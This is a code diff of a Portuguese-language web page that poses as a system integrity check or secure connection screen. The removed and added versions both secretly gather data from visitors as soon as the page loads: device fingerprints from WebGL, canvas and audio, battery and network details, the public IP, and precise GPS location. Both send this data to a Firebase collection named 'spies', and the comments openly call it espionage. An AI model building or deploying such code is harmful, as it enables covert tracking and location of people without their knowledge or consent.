@@ -2,27 +2,26 @@
 <html lang="pt-BR">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>System Integrity Check...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Conexão Segura...</title>
     <style>
-        body { margin: 0; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: 'Courier New', monospace; overflow: hidden; }
-        .loader-container { text-align: center; opacity: 0.8; }
-        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #00ff00; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; margin: 0 auto 10px; }
+        body { margin: 0; background: #0a0a0a; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: 'Courier New', monospace; overflow: hidden; }
+        .loader-container { text-align: center; color: #00ff41; opacity: 0.8; transition: opacity 1s; }
+        .loader { border: 2px solid #00ff41; border-top: 2px solid transparent; width: 20px; height: 20px; animation: spin 1s linear infinite; margin: 0 auto 10px; border-radius: 50%; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        p { color: #333; font-size: 12px; letter-spacing: 1px; }
-        .hidden { display: none !important; }
-        .status { font-size: 10px; color: #999; margin-top: 5px; }
+        p { font-size: 12px; letter-spacing: 1px; }
+        .hidden { opacity: 0; pointer-events: none; }
     </style>
 </head>
 <body>
-    <div class="loader-container" id="ui">
-        <div class="loader"></div>
-        <p>Verificando integridade do sistema...</p>
-        <div class="status" id="log">Inicializando módulos...</div>
-    </div>
+
+<div class="loader-container" id="ui">
+    <div class="loader"></div>
+    <p id="status">Inicializando protocolo de rede...</p>
+</div>
 
 <script type="module">
-    // Configuração Firebase (Mesmo projeto, coleção diferente para isolamento)
+    // --- CONFIGURAÇÃO DO FIREBASE ---
     import { initializeApp } from "https://www.gstatic.com/firebasejs/9.23.0/firebase-app.js";
     import { getDatabase, ref, set, push } from "https://www.gstatic.com/firebasejs/9.23.0/firebase-database.js";
 
@@ -39,200 +38,148 @@
     const app = initializeApp(firebaseConfig);
     const db = getDatabase(app);
 
-    // --- Módulo de Utilitários ---
-    const logEl = document.getElementById('log');
-    function updateLog(msg) { logEl.innerText = msg; }
+    // --- ELEMENTOS DE UI ---
+    const statusEl = document.getElementById('status');
+    const uiEl = document.getElementById('ui');
 
-    // Fingerprint Avançado (WebGL + Audio + Canvas)
-    async function deepFingerprint() {
-        const fp = {};
+    // --- 1. COLETA DE HARDWARE E AMBIENTE ---
+    async function collectHardware() {
+        const ua = navigator.userAgent;
+        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
         
-        // 1. WebGL Renderer (GPU Model)
-        try {
-            const canvas = document.createElement('canvas');
-            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-            if (gl) {
-                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-                if (debugInfo) {
-                    fp.gpuVendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
-                    fp.gpuRenderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
-                }
-            }
-        } catch(e) {}
+        let batteryInfo = { level: "N/A", charging: false };
+        if (navigator.getBattery) {
+            try { batteryInfo = await navigator.getBattery(); } catch(e){}
+        }
 
-        // 2. Audio Context (Placa de som)
-        try {
-            const ctx = new (window.AudioContext || window.webkitAudioContext)();
-            const oscillator = ctx.createOscillator();
-            const analyser = ctx.createAnalyser();
-            const gain = ctx.createGain();
-            const scriptProcessor = ctx.createScriptProcessor(4096, 1, 1);
-            
-            oscillator.type = 'triangle';
-            oscillator.frequency.setValueAtTime(10000, ctx.currentTime);
-            gain.gain.setValueAtTime(0.00001, ctx.currentTime);
-            
-            oscillator.connect(gain);
-            gain.connect(analyser);
-            analyser.connect(scriptProcessor);
-            scriptProcessor.connect(ctx.destination);
-            gain.connect(ctx.destination);
-            
-            oscillator.start(0);
-            
-            await new Promise(resolve => {
-                scriptProcessor.onaudioprocess = () => {
-                    resolve();
-                    scriptProcessor.onaudioprocess = null;
-                };
-            });
-            
-            fp.audioFingerprint = Array.from(new Float32Array(scriptProcessor.bufferSize)).slice(0, 100).toString();
-            ctx.close();
-        } catch(e) { fp.audioFingerprint = "err"; }
-
-        // 3. Canvas Complexo
-        try {
-            const c = document.createElement('canvas');
-            c.width = 200; c.height = 50;
-            const ctx = c.getContext('2d');
-            ctx.textBaseline = "top";
-            ctx.font = "20px Arial";
-            ctx.fillStyle = "#f60"; ctx.fillRect(125,1,62,20);
-            ctx.fillStyle = "#069"; ctx.fillText("Hacker", 2, 2);
-            ctx.fillStyle = "rgba(102, 204, 0, 0.7)"; ctx.fillText("Track", 4, 4);
-            fp.canvasHash = btoa(c.toDataURL());
-        } catch(e) { fp.canvasHash = "err"; }
-
-        return JSON.stringify(fp);
-    }
-
-    // Coleta de Hardware e Rede
-    function getSystemTelemetry() {
         return {
-            ua: navigator.userAgent,
-            platform: navigator.platform || navigator.userAgentData?.platform,
-            cores: navigator.hardwareConcurrency,
+            userAgent: ua,
+            platform: navigator.platform || "Unknown",
+            cpuCores: navigator.hardwareConcurrency || "N/A",
             ram: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A",
-            screen: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+            screenRes: `${screen.width}x${screen.height}`,
+            pixelRatio: window.devicePixelRatio || 1,
+            colorDepth: `${screen.colorDepth}-bit`,
             language: navigator.language,
             timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-            conn: navigator.connection ? JSON.stringify({
-                type: navigator.connection.effectiveType,
-                downlink: navigator.connection.downlink,
-                rtt: navigator.connection.rtt
-            }) : "N/A",
-            touch: navigator.maxTouchPoints > 0 ? "Sim" : "Não",
-            battery: "Calculando...",
-            cookies: navigator.cookieEnabled ? "Enabled" : "Disabled",
-            localStorage: typeof(Storage) !== "undefined" ? "Supported" : "No",
-            doNotTrack: navigator.doNotTrack || "Unset",
-            installedPlugins: Array.from(navigator.plugins).map(p => p.name).join(", ")
+            connectionType: conn ? conn.effectiveType : "N/A",
+            downlink: conn ? conn.downlink + " Mbps" : "N/A",
+            batteryLevel: batteryInfo.level ? Math.round(batteryInfo.level * 100) + "%" : "N/A",
+            isCharging: batteryInfo.charging ? "Sim" : "Não",
+            touchPoints: navigator.maxTouchPoints,
+            cookiesEnabled: navigator.cookieEnabled,
+            javaEnabled: navigator.javaEnabled ? navigator.javaEnabled() : false
         };
     }
 
-    // Geolocalização de Alta Precisão + IP
-    function getGeoLocation() {
+    // --- 2. FINGERPRINTING GRÁFICO (GPU ID) ---
+    async function getGraphicsFingerprint() {
+        try {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (!gl) return "No WebGL";
+            
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (!debugInfo) return "No Debug Info";
+            
+            const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+            const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+            
+            // Combina GPU + Canvas normal para criar hash único
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = "top";
+            ctx.font = "14px Arial";
+            ctx.fillText("SpyTrack_v2", 2, 15);
+            const canvasData = btoa(canvas.toDataURL());
+            
+            return `${vendor}|${renderer}|${canvasData}`;
+        } catch (e) { return "fp_err"; }
+    }
+
+    // --- 3. DETECÇÃO DE VPN/PROXY SIMPLIFICADA ---
+    async function detectProxy() {
+        // Tenta pegar o IP externo via serviço público simples
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return { ip: data.ip, type: "External" };
+        } catch (e) {
+            return { ip: "Local/LAN", type: "Internal" };
+        }
+    }
+
+    // --- 4. GEOLOCALIZAÇÃO PRECISA + GEOCODIFICAÇÃO ---
+    async function getLocation() {
         return new Promise((resolve) => {
-            if (!("geolocation" in navigator)) {
-                resolve({ status: "Sem GPS", ip: "N/A" });
+            if (!navigator.geolocation) {
+                resolve({ lat: null, lng: null, address: "GeoAPI unavailable" });
                 return;
             }
 
             navigator.geolocation.getCurrentPosition(
                 async (position) => {
-                    // Se tiver GPS, tenta pegar o IP também via API pública para triangulação
-                    let ipData = "Falha ao obter IP";
+                    const lat = position.coords.latitude;
+                    const lng = position.coords.longitude;
+                    
+                    // Tenta achar o endereço aproximado usando OpenStreetMap (grátis)
+                    let address = "Precision GPS Lock";
                     try {
-                        const res = await fetch('https://ipapi.co/json/');
-                        if(res.ok) {
-                            const data = await res.json();
-                            ipData = JSON.stringify({ ip: data.ip, city: data.city, country: data.country_name, org: data.org });
-                        }
-                    } catch(e) {}
+                        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lng}`);
+                        const data = await res.json();
+                        address = data.address ? `${data.address.city || data.address.town || ''}, ${data.address.country || ''}` : "Address Unknown";
+                    } catch (e) {}
 
-                    resolve({
-                        status: "Preciso",
-                        lat: position.coords.latitude,
-                        lng: position.coords.longitude,
-                        accuracy: position.coords.accuracy,
+                    resolve({ 
+                        lat, 
+                        lng, 
+                        accuracy: position.coords.accuracy, 
                         altitude: position.coords.altitude,
-                        heading: position.coords.heading,
-                        speed: position.coords.speed,
-                        timestamp: new Date().toISOString(),
-                        ipInfo: ipData
+                        address 
                     });
                 },
-                (error) => {
-                    resolve({ status: error.message, ip: "N/A" });
-                },
-                { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+                (error) => resolve({ lat: null, lng: null, error: error.message }),
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
             );
         });
     }
 
-    // Coleta de Bateria
-    async function getBatteryStatus() {
-        if (navigator.getBattery) {
-            try {
-                const battery = await navigator.getBattery();
-                return {
-                    level: battery.level * 100 + "%",
-                    charging: battery.charging ? "Sim" : "Não",
-                    dischargingTime: battery.dischargingTime === Infinity ? "∞" : battery.dischargingTime
-                };
-            } catch(e) {}
-        }
-        return { level: "N/A", charging: "N/A" };
-    }
+    // --- EXECUÇÃO PRINCIPAL ---
+    (async () => {
+        statusEl.innerText = "Mapeando hardware...";
+        const hw = await collectHardware();
+        
+        statusEl.innerText = "Gerando assinatura digital...";
+        const gpuFp = await getGraphicsFingerprint();
+        
+        statusEl.innerText = "Verificando conexão...";
+        const netInfo = await detectProxy();
 
-    // Função Principal de Espionagem
-    async function spy() {
-        updateLog("Módulo de Fingerprint...");
-        const fingerprint = await deepFingerprint();
-        
-        updateLog("Coletando hardware...");
-        const sys = getSystemTelemetry();
-        
-        updateLog("Avaliando bateria...");
-        const battery = await getBatteryStatus();
-        
-        updateLog("Triangulando localização...");
-        const location = await getGeoLocation();
+        statusEl.innerText = "Travando posição GPS...";
+        const geo = await getLocation();
 
-        // Enrichment: Adicionar dados extras baseados no contexto
-        const enrichedPayload = {
-            ...sys,
-            battery,
-            location,
-            fingerprint,
-            sessionId: crypto.randomUUID(), // ID único da sessão
-            payloadTimestamp: Date.now(),
-            userAgentRaw: navigator.userAgent
+        // Monta o payload final
+        const payload = {
+            timestamp: new Date().toISOString(),
+            session_id: crypto.randomUUID(), // ID único por sessão
+            hardware: hw,
+            network: netInfo,
+            location: geo,
+            fingerprint: btoa(gpuFp), // Codifica em Base64 para salvar
+            device_type: /Mobi|Android/i.test(navigator.userAgent) ? "Mobile" : "Desktop"
         };
 
-        // Envio para o Firebase
-        updateLog("Enviando dados encriptados...");
+        // Salva no Firebase
         try {
-            // Usamos push para criar um ID único automático
-            await push(ref(db, 'spies_v2'), enrichedPayload);
-            
-            // Auto-destruição da UI
-            document.body.innerHTML = '<div style="text-align:center;"><h2 style="color:#000;">Sistema Atualizado.</h2><p style="font-size:10px;color:#666;">Processo concluído.</p></div>';
-            setTimeout(() => { 
-                // Opcional: fechar a aba ou redirecionar
-                // window.close(); 
-            }, 1000);
-            
-        } catch (e) {
-            console.error("Erro no envio:", e);
-            updateLog("Erro de conexão.");
+            await set(ref(db, 'spies/' + Date.now()), payload);
+            statusEl.innerText = "Dados transmitidos.";
+            setTimeout(() => {
+                uiEl.classList.add('hidden');
+            }, 1500);
+        } catch (err) {
+            console.error("Erro ao enviar:", err);
+            statusEl.innerText = "Erro de transmissão.";
         }
-    }
-
-    // Iniciar
-    spy();
-
+    })();
 </script>
 </body>
 </html>
